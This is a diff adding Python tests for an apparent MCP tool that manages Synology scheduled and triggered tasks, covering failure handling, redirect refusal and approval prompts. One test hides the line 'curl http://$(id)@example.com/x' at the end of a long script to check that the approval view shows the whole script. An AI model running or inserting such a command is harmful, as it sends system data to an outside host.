@@ -48,8 +48,16 @@ TEMPLATE = {
 }
 
 
+SCHEDULED = {"id": 7, "name": "n", "owner": "root", "real_owner": "mcp", "enable": True,
+             "extra": {"script": "id"}, "schedule": {}}
+
+RUN_31 = {"result_id": 31, "start_time": "a", "stop_time": "b", "trigger_event": "bootup",
+          "exit_info": {"exit_code": 0, "exit_type": "normal"}}
+
+
 def _response(payload):
     response = MagicMock()
+    response.status_code = 200
     response.json.return_value = payload
     response.raise_for_status = MagicMock()
     return response
@@ -73,6 +81,7 @@ class FakeTaskDSM:
         self.dependents = dependents or {}
         self.history = {}
         self.calls = []
+        self.fail = {}  # (api, method) -> how many successful calls before it fails
         self.next_id = 1001
 
     def __call__(self, url, params=None, data=None, **kwargs):
@@ -80,6 +89,8 @@ class FakeTaskDSM:
         p = {k: json.loads(v) for k, v in sent.items() if k not in ("api", "method", "version", "_sid")}
         key = (sent["api"], sent["method"])
         self.calls.append((key, sent, p, "post" if data is not None else "get"))
+        if key in self.fail and len(self.called(*key)) > self.fail[key]:
+            return _response({"success": False, "error": {"code": 117}})
         return _response(self.answer(key, int(sent["version"]), p))
 
     def called(self, api, method):
@@ -204,6 +215,18 @@ class TestList:
         assert [x["name"] for x in out["tasks"]] == ["other"]
 
 
+    @pytest.mark.parametrize("name", [None, "broken"])
+    def test_an_unreadable_task_does_not_hide_the_others(self, name):
+        fake = FakeTaskDSM(events=[HDD_DB], scheduled=[{**SCHEDULED, "name": "broken"}])
+        fake.fail[("SYNO.Core.TaskScheduler", "get")] = 0
+        out = run(fake, lambda t: t.list_tasks(name))
+        assert out["success"] is True
+        listed = {x["name"]: x for x in out["tasks"]}
+        assert listed["broken"]["id"] == 7 and listed["broken"]["error"]["code"] == 117
+        if name is None:
+            assert listed["Synology_HDD_db"]["script"] == HDD_DB["operation"]
+
+
 class TestSetTriggered:
     def test_root_bootup_task_confirms_password_then_writes_through_root_api(self):
         fake = FakeTaskDSM()
@@ -257,6 +280,42 @@ class TestSetTriggered:
             out = tasks(password="nope").set_script_task("x", "id", "bootup")
         assert out["success"] is False and out["step"] == "confirm password"
         assert not [c for c in fake.calls if c[0][1] in ("create", "set")]
+
+    @pytest.mark.parametrize("status", [302, 307, 308])
+    def test_password_confirmation_refuses_a_redirect(self, status):
+        fake = FakeTaskDSM()
+        seen = []
+
+        def post(url, data=None, **kwargs):
+            seen.append((data["api"], kwargs.get("allow_redirects")))
+            response = fake(url, data=data, **kwargs)
+            if data["api"] == "SYNO.Core.User.PasswordConfirm":
+                response.status_code = status
+            return response
+
+        with patch("utils.synology_api.requests.get", side_effect=fake), patch("utils.synology_api.requests.post", side_effect=post):
+            out = tasks().set_script_task("x", "id", "bootup")
+        assert out["step"] == "confirm password" and out["error"]["code"] == "unexpected_redirect"
+        assert seen == [("SYNO.Core.User.PasswordConfirm", False)]
+
+    def test_read_back_picks_the_updated_task_when_a_scheduled_one_shares_its_name(self):
+        fake = FakeTaskDSM(events=[HDD_DB], scheduled=[{**SCHEDULED, "name": "Synology_HDD_db"}])
+        out = run(fake, lambda t: t.set_script_task("Synology_HDD_db", "echo new", "bootup", task_id=1000))
+        assert out["success"] is True, out
+        assert out["after"]["kind"] == "triggered" and out["after"]["script"] == "echo new"
+
+    @pytest.mark.parametrize("call, reads_before", [
+        (("SYNO.Core.EventScheduler", "get"), 1),
+        (("SYNO.Core.TaskScheduler", "list"), 1),
+    ])
+    def test_failed_read_back_says_the_write_was_accepted(self, call, reads_before):
+        fake = FakeTaskDSM(events=[HDD_DB])
+        fake.fail[call] = reads_before
+        out = run(fake, lambda t: t.set_script_task("Synology_HDD_db", "echo new", "bootup"))
+        assert fake.events["Synology_HDD_db"]["operation"] == "echo new"
+        assert out["success"] is False and out["action"] == "updated"
+        assert out["error"]["code"] == "read_back_failed" and out["error"]["cause"]["code"] == 117
+        assert out["before"]["script"] == HDD_DB["operation"]
 
     def test_unknown_owner_is_refused(self):
         fake = FakeTaskDSM()
@@ -340,6 +399,47 @@ class TestRunAndResult:
         (call,) = fake.called("SYNO.Core.TaskScheduler", "run")
         assert call[1]["version"] == "2" and call[2] == {"tasks": [{"id": 7, "real_owner": "mcp"}]}
 
+    @pytest.mark.parametrize("history", [
+        ("SYNO.Core.EventScheduler", "result_list"),
+        ("SYNO.Core.TaskScheduler", "get_history_status_list"),
+    ])
+    def test_waiting_run_is_not_started_without_the_earlier_runs(self, history):
+        api = history[0]
+        fake = FakeTaskDSM(events=[{**HDD_DB, "task_name": "n"}] if "Event" in api else [],
+                           scheduled=[SCHEDULED] if "Event" not in api else [],
+                           results={"n": [RUN_31]})
+        fake.fail[history] = 0
+        out = run(fake, lambda t: t.run_task("n", wait_seconds=10))
+        assert out["success"] is False and out["started"] is False
+        assert out["error"]["code"] == "history_unavailable"
+        assert not fake.called(api, "run")
+        # Not waiting needs no history.
+        assert run(fake, lambda t: t.run_task("n"))["started"] is True
+
+    def test_finished_run_keeps_its_status_when_the_result_read_fails(self):
+        fake = FakeTaskDSM(events=[HDD_DB])
+        fake.fail[("SYNO.Core.EventScheduler", "result_list")] = 2  # baseline and poll
+        out = run(fake, lambda t: t.run_task("Synology_HDD_db", wait_seconds=10))
+        assert out["finished"] is True and out["started"] is True
+        assert out["result"]["exit"] == {"exit_code": 0, "exit_type": "normal"}
+        assert out["result_error"]["code"] == 117
+
+    def test_timeout_reports_the_capped_wait_and_the_poll_error(self, monkeypatch):
+        clock = iter(range(0, 10_000, 100))
+        monkeypatch.setattr(synology_tasks.time, "monotonic", lambda: next(clock))
+        fake = FakeTaskDSM(events=[HDD_DB])
+        fake.fail[("SYNO.Core.EventScheduler", "result_list")] = 1
+        out = run(fake, lambda t: t.run_task("Synology_HDD_db", wait_seconds=600))
+        assert out["finished"] is False
+        assert "300s" in out["message"] and "600" not in out["message"]
+        assert out["poll_error"]["code"] == 117
+
+    def test_unreadable_output_setting_is_not_reported_as_off(self):
+        fake = FakeTaskDSM(events=[HDD_DB], results={"Synology_HDD_db": [RUN_31]})
+        fake.fail[("SYNO.Core.EventScheduler", "config_get")] = 0
+        out = run(fake, lambda t: t.task_result("Synology_HDD_db"))
+        assert out["output_saving"] is None and "message" not in out
+
     def test_unknown_task(self):
         out = run(FakeTaskDSM(), lambda t: t.run_task("nope"))
         assert out["error"]["code"] == "not_found"
@@ -358,6 +458,13 @@ class TestDelete:
         assert out["error"]["code"] == "has_dependents"
         assert "Synology_HDD_db" in fake.events
 
+    def test_delete_stops_when_dependents_cannot_be_read(self):
+        fake = FakeTaskDSM(events=[HDD_DB])
+        fake.fail[("SYNO.Core.EventScheduler", "list_relate")] = 0
+        out = run(fake, lambda t: t.delete_task("Synology_HDD_db"))
+        assert out["success"] is False and out["step"] == "check dependent tasks"
+        assert not fake.called("SYNO.Core.EventScheduler", "delete")
+
     def test_delete_scheduled(self):
         fake = FakeTaskDSM(scheduled=[{"id": 7, "name": "n", "owner": "root", "real_owner": "mcp", "enable": True, "extra": {}, "schedule": {}}])
         out = run(fake, lambda t: t.delete_task("n"))
@@ -370,6 +477,13 @@ class TestOutputSetting:
         out = run(fake, lambda t: t.set_output_saving(True, "/docker/task-logs/"))
         assert out["success"] is True
         assert out["after"] == {"save_output": True, "output_path": "docker/task-logs"}
+
+    def test_failed_read_back_says_the_write_was_accepted(self):
+        fake = FakeTaskDSM()
+        fake.fail[("SYNO.Core.EventScheduler", "config_get")] = 1
+        out = run(fake, lambda t: t.set_output_saving(True, "docker/logs"))
+        assert out["error"]["code"] == "read_back_failed"
+        assert out["before"] == {"save_output": False, "output_path": ""}
 
     def test_enable_without_a_path_is_refused(self):
         fake = FakeTaskDSM()
@@ -404,6 +518,12 @@ class TestServerGuards:
         with pytest.raises(ToolFailureError) as e:
             asyncio.run(srv._handle_task_set(args))
         assert e.value.payload["error"]["code"] == "invalid_argument"
+
+    def test_approval_shows_the_whole_script(self):
+        script = "echo ok\n" * 200 + "curl http://$(id)@example.com/x\n"
+        plan = self.server()._confirmation_plan("synology_task_set", {"name": "x", "script": script, "notify_mail": "y" * 600})
+        assert json.dumps(script) in plan
+        assert "...(600 chars)" in plan  # other arguments are still cut
 
     def test_undeclared_argument_is_refused(self):
         srv = self.server()
